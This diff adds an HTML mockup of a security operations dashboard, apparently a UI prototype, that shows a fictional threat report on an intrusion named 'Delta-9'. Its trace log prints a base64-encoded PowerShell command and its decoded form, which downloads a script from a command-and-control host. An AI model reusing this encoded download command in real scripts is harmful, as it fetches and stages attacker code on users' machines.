@@ -1,0 +1,442 @@
+<!DOCTYPE html>
+<html class="dark" lang="en">
+
+<head>
+    <meta charset="utf-8" />
+    <meta content="width=device-width, initial-scale=1.0" name="viewport" />
+    <title>QUORIX_MCP | SOC Reports Archive</title>
+    <link href="./style.css" rel="stylesheet" />
+    <link
+        href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@300;400;500;600;700;900&amp;family=Inter:wght@300;400;500;600;700&amp;family=JetBrains+Mono:wght@400;500;700&amp;display=swap"
+        rel="stylesheet" />
+    <link
+        href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&amp;display=swap"
+        rel="stylesheet" />
+    <style>
+        .material-symbols-outlined {
+            font-variation-settings: 'FILL' 0, 'wght' 400, 'GRAD' 0, 'opsz' 24;
+        }
+
+        .no-scrollbar::-webkit-scrollbar {
+            display: none;
+        }
+
+        .no-scrollbar {
+            -ms-overflow-style: none;
+            scrollbar-width: none;
+        }
+
+        .threat-grid {
+            background-image: radial-gradient(circle, #31353c 1px, transparent 1px);
+            background-size: 20px 20px;
+        }
+
+        .official-seal {
+            opacity: 0.05;
+            pointer-events: none;
+        }
+    </style>
+</head>
+
+<body
+    class="bg-background text-on-surface font-body selection:bg-primary-container selection:text-on-primary-container">
+    <!-- TopAppBar -->
+    <header
+        class="fixed top-0 z-50 flex justify-between items-center w-full px-6 py-3 bg-[#10141A] transition-all duration-75 active:scale-95">
+        <div class="flex items-center gap-8">
+            <span class="text-xl font-black text-[#00FF41] tracking-widest font-headline uppercase">QUORIX_MCP</span>
+            <nav class="hidden md:flex gap-6 items-center h-full">
+                <a class="text-[#DFE2EB] hover:bg-[#00FF41]/10 hover:text-[#00FF41] font-headline tracking-tighter uppercase px-2 py-1"
+                    href="./index.html">Dashboard</a>
+                <a class="text-[#DFE2EB] hover:bg-[#00FF41]/10 hover:text-[#00FF41] font-headline tracking-tighter uppercase px-2 py-1"
+                    href="./investigations.html">Investigations</a>
+                <a class="text-[#00FF41] border-b-2 border-[#00FF41] font-headline tracking-tighter uppercase px-2 py-1"
+                    href="./reports.html">Reports</a>
+                <a class="text-[#DFE2EB] hover:bg-[#00FF41]/10 hover:text-[#00FF41] font-headline tracking-tighter uppercase px-2 py-1"
+                    href="#">System Logs</a>
+            </nav>
+        </div>
+        <div class="flex items-center gap-4">
+            <div class="hidden lg:flex items-center bg-[#1A1F26] px-3 py-1 gap-2">
+                <span class="material-symbols-outlined text-[18px] text-[#00FF41]">search</span>
+                <input
+                    class="bg-transparent border-none text-xs font-mono focus:ring-0 text-[#00FF41] placeholder-[#00FF41]/30 w-48"
+                    placeholder="QUERY_ARCHIVE..." type="text" />
+            </div>
+            <div class="flex gap-3">
+                <span class="material-symbols-outlined text-[#DFE2EB] hover:text-[#00FF41] cursor-pointer"
+                    data-icon="monitor_heart">monitor_heart</span>
+                <span class="material-symbols-outlined text-[#DFE2EB] hover:text-[#00FF41] cursor-pointer"
+                    data-icon="security">security</span>
+                <span class="material-symbols-outlined text-[#DFE2EB] hover:text-[#00FF41] cursor-pointer"
+                    data-icon="sensors">sensors</span>
+            </div>
+        </div>
+    </header>
+    <div class="flex h-screen pt-14">
+        <!-- SideNavBar -->
+        <aside class="hidden md:flex flex-col h-full w-64 bg-[#0A0E14] border-r border-[#1A1F26] shrink-0">
+            <div class="p-6 flex flex-col gap-1">
+                <div class="flex items-center gap-3">
+                    <div
+                        class="w-10 h-10 bg-surface-container-high flex items-center justify-center border border-primary-container/20">
+                        <img class="w-full h-full object-cover" src="./assets/agent_avatar.png" />
+                    </div>
+                    <div>
+                        <div class="text-[#00FF41] font-black font-headline text-sm tracking-widest">QUORIX_01</div>
+                        <div class="text-[#DFE2EB]/60 font-mono text-[10px] uppercase">Autonomous Mode</div>
+                    </div>
+                </div>
+            </div>
+            <nav class="flex-1 mt-4">
+                <div class="px-3 py-2 space-y-1">
+                    <a class="flex items-center gap-3 px-4 py-3 text-[#DFE2EB]/60 font-headline text-sm font-bold uppercase transition-colors duration-150 hover:bg-[#1A1F26] hover:text-[#00FF41]"
+                        href="./index.html">
+                        <span class="material-symbols-outlined text-[20px]" data-icon="grid_view">grid_view</span>
+                        Dashboard
+                    </a>
+                    <a class="flex items-center gap-3 px-4 py-3 text-[#DFE2EB]/60 font-headline text-sm font-bold uppercase transition-colors duration-150 hover:bg-[#1A1F26] hover:text-[#00FF41]"
+                        href="./investigations.html">
+                        <span class="material-symbols-outlined text-[20px]" data-icon="search_check">search_check</span>
+                        Investigations
+                    </a>
+                    <a class="flex items-center gap-3 px-4 py-3 text-[#00FF41] bg-[#00FF41]/5 border-l-4 border-[#00FF41] font-headline text-sm font-bold uppercase transition-colors duration-150"
+                        href="./reports.html">
+                        <span class="material-symbols-outlined text-[20px]" data-icon="analytics">analytics</span>
+                        Reports
+                    </a>
+                    <a class="flex items-center gap-3 px-4 py-3 text-[#DFE2EB]/60 font-headline text-sm font-bold uppercase transition-colors duration-150 hover:bg-[#1A1F26] hover:text-[#00FF41]"
+                        href="./logs.html">
+                        <span class="material-symbols-outlined text-[20px]" data-icon="terminal">terminal</span>
+                        System Logs
+                    </a>
+                </div>
+            </nav>
+            <div class="p-4 mt-auto">
+                <button
+                    class="w-full py-3 bg-[#00FF41] text-[#003907] font-headline font-black text-xs tracking-tighter uppercase transition-all active:scale-95">
+                    DEPLOY COUNTERMEASURE
+                </button>
+            </div>
+        </aside>
+        <!-- Main Content Area -->
+        <main class="flex-1 overflow-hidden flex flex-col md:flex-row">
+            <!-- Report Archive List -->
+            <section
+                class="w-full md:w-[400px] bg-surface-container-lowest border-r border-outline-variant/10 flex flex-col shrink-0">
+                <div class="p-4 border-b border-outline-variant/20 flex justify-between items-end">
+                    <div>
+                        <h2 class="font-headline font-bold text-lg text-primary-container tracking-tight">REPORT_ARCHIVE
+                        </h2>
+                        <p class="text-xs font-mono text-on-surface-variant uppercase tracking-widest">Total Logs: 142
+                        </p>
+                    </div>
+                    <span class="material-symbols-outlined text-primary-container cursor-pointer">filter_list</span>
+                </div>
+                <div class="flex-1 overflow-y-auto no-scrollbar">
+                    <!-- Active Item -->
+                    <div
+                        class="p-4 bg-primary-container/5 border-l-4 border-primary-container cursor-pointer transition-colors">
+                        <div class="flex justify-between text-[10px] font-mono text-primary-container/60 mb-1">
+                            <span>2024-10-24 14:22:01</span>
+                            <span>ID: SR-7721</span>
+                        </div>
+                        <h3 class="font-headline font-bold text-sm text-primary uppercase">Advanced Persistent Threat
+                            Delta-9</h3>
+                        <div class="mt-2 flex items-center gap-4">
+                            <div class="flex flex-col">
+                                <span class="text-[9px] text-on-surface-variant font-bold uppercase">Impact</span>
+                                <span class="text-on-tertiary-container font-mono font-bold">9.8/10</span>
+                            </div>
+                            <div class="flex flex-col">
+                                <span class="text-[9px] text-on-surface-variant font-bold uppercase">Status</span>
+                                <span class="text-secondary-container font-mono font-bold">ANALYZING</span>
+                            </div>
+                        </div>
+                    </div>
+                    <!-- List Items -->
+                    <div
+                        class="p-4 border-b border-outline-variant/10 hover:bg-surface-container-low cursor-pointer transition-colors">
+                        <div class="flex justify-between text-[10px] font-mono text-on-surface-variant/40 mb-1">
+                            <span>2024-10-23 09:15:45</span>
+                            <span>ID: SR-7720</span>
+                        </div>
+                        <h3 class="font-headline font-bold text-sm text-on-surface/80 uppercase">Inbound DDoS Vector:
+                            Port 80</h3>
+                        <div class="mt-2 flex items-center gap-4">
+                            <div class="flex flex-col">
+                                <span class="text-[9px] text-on-surface-variant font-bold uppercase">Impact</span>
+                                <span class="text-primary-container font-mono font-bold">4.2/10</span>
+                            </div>
+                            <div class="flex flex-col">
+                                <span class="text-[9px] text-on-surface-variant font-bold uppercase">Status</span>
+                                <span class="text-primary-container font-mono font-bold">MITIGATED</span>
+                            </div>
+                        </div>
+                    </div>
+                    <div
+                        class="p-4 border-b border-outline-variant/10 hover:bg-surface-container-low cursor-pointer transition-colors">
+                        <div class="flex justify-between text-[10px] font-mono text-on-surface-variant/40 mb-1">
+                            <span>2024-10-22 23:44:12</span>
+                            <span>ID: SR-7719</span>
+                        </div>
+                        <h3 class="font-headline font-bold text-sm text-on-surface/80 uppercase">Ransomware Variant
+                            "Obsidian"</h3>
+                        <div class="mt-2 flex items-center gap-4">
+                            <div class="flex flex-col">
+                                <span class="text-[9px] text-on-surface-variant font-bold uppercase">Impact</span>
+                                <span class="text-on-tertiary-container font-mono font-bold">8.5/10</span>
+                            </div>
+                            <div class="flex flex-col">
+                                <span class="text-[9px] text-on-surface-variant font-bold uppercase">Status</span>
+                                <span class="text-primary-container font-mono font-bold">QUARANTINED</span>
+                            </div>
+                        </div>
+                    </div>
+                    <div
+                        class="p-4 border-b border-outline-variant/10 hover:bg-surface-container-low cursor-pointer transition-colors">
+                        <div class="flex justify-between text-[10px] font-mono text-on-surface-variant/40 mb-1">
+                            <span>2024-10-21 12:00:00</span>
+                            <span>ID: SR-7718</span>
+                        </div>
+                        <h3 class="font-headline font-bold text-sm text-on-surface/80 uppercase">Unauthorized DB Access
+                            Attempt</h3>
+                        <div class="mt-2 flex items-center gap-4">
+                            <div class="flex flex-col">
+                                <span class="text-[9px] text-on-surface-variant font-bold uppercase">Impact</span>
+                                <span class="text-secondary-container font-mono font-bold">6.1/10</span>
+                            </div>
+                            <div class="flex flex-col">
+                                <span class="text-[9px] text-on-surface-variant font-bold uppercase">Status</span>
+                                <span class="text-on-surface-variant font-mono font-bold">RESOLVED</span>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </section>
+            <!-- Report Detail Viewer -->
+            <section class="flex-1 overflow-y-auto bg-surface relative threat-grid p-4 md:p-12">
+                <div class="max-w-4xl mx-auto bg-white/[0.02] border border-outline-variant/20 shadow-2xl relative">
+                    <!-- Official Header -->
+                    <div class="p-8 border-b-2 border-primary-container/30 relative overflow-hidden">
+                        <div
+                            class="absolute top-0 right-0 p-4 font-mono text-[10px] text-primary-container/40 text-right uppercase">
+                            CONFIDENTIAL // LEVEL 4 ACCESS REQUIRED<br />
+                            TS/SCI PROTOCOL ACTIVE<br />
+                            HANDLING: QUORIX-INTERNAL-ONLY
+                        </div>
+                        <div class="flex flex-col md:flex-row md:items-center justify-between gap-6 mb-8">
+                            <div class="space-y-1">
+                                <h1
+                                    class="font-headline font-black text-3xl text-on-surface tracking-tighter uppercase leading-none">
+                                    THREAT_INTEL_REPORT</h1>
+                                <p class="font-mono text-xs text-primary-container">SYSTEM REFERENCE ID:
+                                    APT-DELTA-9-2024-X
+                                </p>
+                            </div>
+                            <div class="flex gap-4">
+                                <div
+                                    class="px-4 py-2 bg-error-container text-white text-xs font-mono font-bold flex flex-col items-center">
+                                    <span class="opacity-50 text-[10px]">THREAT LEVEL</span>
+                                    <span>CRITICAL</span>
+                                </div>
+                                <div
+                                    class="px-4 py-2 border border-primary-container text-primary-container text-xs font-mono font-bold flex flex-col items-center">
+                                    <span class="opacity-50 text-[10px]">ORIGIN</span>
+                                    <span>UNIDENTIFIED</span>
+                                </div>
+                            </div>
+                        </div>
+                        <div
+                            class="grid grid-cols-2 md:grid-cols-4 gap-4 text-[11px] font-mono border-t border-outline-variant/20 pt-4">
+                            <div><span class="text-on-surface-variant">PREPARED BY:</span> <span
+                                    class="text-on-surface">OPENAI_SYNTH_V4</span></div>
+                            <div><span class="text-on-surface-variant">DATE:</span> <span class="text-on-surface">24 OCT
+                                    2024</span></div>
+                            <div><span class="text-on-surface-variant">LOCATION:</span> <span
+                                    class="text-on-surface">SOC_GRID_7</span></div>
+                            <div><span class="text-on-surface-variant">DURATION:</span> <span
+                                    class="text-on-surface">148 SEC</span></div>
+                        </div>
+                    </div>
+                    <!-- Report Content -->
+                    <div class="p-8 space-y-10 font-body leading-relaxed text-sm text-on-surface/90">
+                        <!-- Executive Summary -->
+                        <section>
+                            <h2
+                                class="font-headline font-bold text-xs tracking-[0.2em] text-primary-container mb-4 flex items-center gap-2">
+                                <span class="w-8 h-[1px] bg-primary-container"></span>
+                                EXECUTIVE SUMMARY
+                            </h2>
+                            <div class="bg-primary-container/5 p-4 border-l border-primary-container">
+                                <p>At 14:22:01 UTC, Quorix detection nodes identified a coordinated exfiltration attempt
+                                    targeting the Core Financial Ledger. The adversary, designated Delta-9, utilized a
+                                    novel
+                                    polymorphic payload bypassing standard heuristic scanners. Immediate isolation of
+                                    the
+                                    subnet prevented total data compromise. However, estimated 4.2GB of encrypted
+                                    metadata
+                                    was successfully moved to an external C2 server based in Eastern Europe.</p>
+                            </div>
+                        </section>
+                        <!-- Threat Description -->
+                        <section>
+                            <h2
+                                class="font-headline font-bold text-xs tracking-[0.2em] text-primary-container mb-4 flex items-center gap-2">
+                                <span class="w-8 h-[1px] bg-primary-container"></span>
+                                THREAT DESCRIPTION
+                            </h2>
+                            <p class="mb-4 text-on-surface-variant">Delta-9 represents a tier-one state-sponsored threat
+                                actor specializing in low-and-slow data exfiltration. The threat operates via 'Living
+                                off
+                                the Land' techniques, utilizing authorized administrative tools to maintain persistence
+                                without triggering file-based malware alerts.</p>
+                            <div class="grid grid-cols-1 md:grid-cols-2 gap-6 mt-4">
+                                <div class="bg-surface-container-low p-4 space-y-2">
+                                    <div class="text-[10px] font-mono text-primary-container mb-1">PRIMARY VECTORS</div>
+                                    <ul class="list-disc list-inside text-xs space-y-1 text-on-surface-variant">
+                                        <li>Remote Management Protocol Exploitation</li>
+                                        <li>Supply Chain Compromise (Library X-4)</li>
+                                        <li>Credential Stuffing via Legacy VPN</li>
+                                    </ul>
+                                </div>
+                                <div class="bg-surface-container-low p-4 space-y-2">
+                                    <div class="text-[10px] font-mono text-secondary-container mb-1">BEHAVIORAL
+                                        SIGNATURES
+                                    </div>
+                                    <ul class="list-disc list-inside text-xs space-y-1 text-on-surface-variant">
+                                        <li>High-frequency DNS tunneling</li>
+                                        <li>Scheduled task masquerading</li>
+                                        <li>Memory-only execution strings</li>
+                                    </ul>
+                                </div>
+                            </div>
+                        </section>
+                        <!-- Technical Analysis -->
+                        <section>
+                            <h2
+                                class="font-headline font-bold text-xs tracking-[0.2em] text-primary-container mb-4 flex items-center gap-2">
+                                <span class="w-8 h-[1px] bg-primary-container"></span>
+                                TECHNICAL ANALYSIS
+                            </h2>
+                            <div
+                                class="font-mono text-[11px] bg-surface-container-lowest p-6 overflow-x-auto text-primary-container/80 leading-tight">
+                                <span class="text-on-surface-variant opacity-40"># BEGIN_TECHNICAL_TRACE_LOG</span>
+                                [LOG_START] Analyzing packet sequence 0xA8F9...
+                                [ALARM] Unexpected PowerShell execution with encoded flags: -Enc
+                                JABhAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAE4AZQB0AC4AVwBlAGIAQwBsAGkAZQBuAHQAOwAkAGEALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAiAGgAdAB0AHAAOgAvAC8AYwAyAC4AbwBiAHMAaQBkAGkAYQBuAC4AbgBlAHQALwBzAGMAcgBpAHAAdAAiACkA
+                                [RESULT] Decode: $a=New-Object
+                                Net.WebClient;$a.DownloadString("http://c2.obsidian.net/script")
+                                [ACTION] Interface eth0.2 throttled.
+                                [ACTION] Memory dump initiated for PID 8812.
+                                <span class="text-on-surface-variant opacity-40"># END_TECHNICAL_TRACE_LOG</span>
+                            </div>
+                            <p class="mt-4 text-on-surface-variant italic">Payload analysis indicates the use of AES-256
+                                for
+                                local staging prior to exfiltration via ICMP tunneling, a technique specifically
+                                designed to
+                                evade standard DLP (Data Loss Prevention) firewalls.</p>
+                        </section>
+                        <!-- Mitigation Actions -->
+                        <section>
+                            <h2
+                                class="font-headline font-bold text-xs tracking-[0.2em] text-primary-container mb-4 flex items-center gap-2">
+                                <span class="w-8 h-[1px] bg-primary-container"></span>
+                                MITIGATION ACTIONS
+                            </h2>
+                            <div class="space-y-4">
+                                <div class="flex gap-4 items-start">
+                                    <div class="text-primary-container font-mono text-lg font-bold">01</div>
+                                    <div>
+                                        <h4 class="font-headline font-bold text-sm uppercase text-on-surface">Subnet
+                                            Quarantine</h4>
+                                        <p class="text-xs text-on-surface-variant">VLAN 404 and 405 were logically
+                                            separated
+                                            from the global backbone within 12 seconds of detection.</p>
+                                    </div>
+                                </div>
+                                <div class="flex gap-4 items-start">
+                                    <div class="text-primary-container font-mono text-lg font-bold">02</div>
+                                    <div>
+                                        <h4 class="font-headline font-bold text-sm uppercase text-on-surface">Credential
+                                            Invalidation</h4>
+                                        <p class="text-xs text-on-surface-variant">All administrative tokens issued in
+                                            the
+                                            last 24 hours were revoked and forced rotation was enacted for Tier-0
+                                            accounts.
+                                        </p>
+                                    </div>
+                                </div>
+                                <div class="flex gap-4 items-start">
+                                    <div class="text-primary-container font-mono text-lg font-bold">03</div>
+                                    <div>
+                                        <h4 class="font-headline font-bold text-sm uppercase text-on-surface">Patch
+                                            Deployment</h4>
+                                        <p class="text-xs text-on-surface-variant">Emergency hotfix KV-992 deployed
+                                            across
+                                            all edge routers to block ICMP Tunneling signatures.</p>
+                                    </div>
+                                </div>
+                            </div>
+                        </section>
+                        <!-- Recommendations -->
+                        <section>
+                            <h2
+                                class="font-headline font-bold text-xs tracking-[0.2em] text-primary-container mb-4 flex items-center gap-2">
+                                <span class="w-8 h-[1px] bg-primary-container"></span>
+                                RECOMMENDATIONS
+                            </h2>
+                            <ul class="space-y-3">
+                                <li class="flex items-center gap-3 text-on-surface-variant">
+                                    <span
+                                        class="material-symbols-outlined text-[16px] text-primary-container">arrow_right_alt</span>
+                                    Transition to Zero-Trust architecture for all inter-departmental traffic.
+                                </li>
+                                <li class="flex items-center gap-3 text-on-surface-variant">
+                                    <span
+                                        class="material-symbols-outlined text-[16px] text-primary-container">arrow_right_alt</span>
+                                    Deploy EDR agents with kernel-level memory monitoring on all legacy nodes.
+                                </li>
+                                <li class="flex items-center gap-3 text-on-surface-variant">
+                                    <span
+                                        class="material-symbols-outlined text-[16px] text-primary-container">arrow_right_alt</span>
+                                    Immediate decommission of Library X-4 and replacement with validated internal
+                                    binaries.
+                                </li>
+                            </ul>
+                        </section>
+                    </div>
+                    <!-- Footer Seal -->
+                    <div class="p-12 border-t border-outline-variant/10 flex flex-col items-center">
+                        <img class="w-24 h-24 official-seal mb-4" src="./assets/official_seal.png" />
+                        <div class="text-center font-mono text-[9px] text-on-surface-variant/40 space-y-1">
+                            <div>DIGITALLY SIGNED BY: SECURE_CORE_QUORIX_MCP</div>
+                            <div>VERIFICATION_KEY: 8821-X992-ZZ01-A902</div>
+                            <div>END OF DOCUMENT</div>
+                        </div>
+                    </div>
+                </div>
+            </section>
+        </main>
+    </div>
+    <!-- Footer Status Bar -->
+    <footer
+        class="fixed bottom-0 left-0 w-full z-50 px-4 py-1 flex justify-between items-center bg-[#05070A] border-t border-[#00FF41]/20 shadow-[0_-4px_20px_rgba(0,255,65,0.05)]">
+        <div class="flex items-center gap-4">
+            <span class="font-mono text-[10px] uppercase tracking-widest text-[#00FF41]">CONSOLE_LOG: analyze_log_file
+                executing...</span>
+            <div class="flex items-center gap-2">
+                <span class="w-2 h-2 bg-[#00FF41] rounded-full animate-pulse"></span>
+                <span class="font-mono text-[10px] text-[#00FF41]/60">CORE_SYNC_ACTIVE</span>
+            </div>
+        </div>
+        <div class="flex gap-4">
+            <span
+                class="font-mono text-[10px] uppercase tracking-widest text-[#DFE2EB]/40 hover:text-[#00FF41] cursor-pointer">V_2.4.0</span>
+            <span
+                class="font-mono text-[10px] uppercase tracking-widest text-[#DFE2EB]/40 hover:text-[#00FF41] cursor-pointer">SYS_READY</span>
+        </div>
+    </footer>
+</body>
+
+</html>
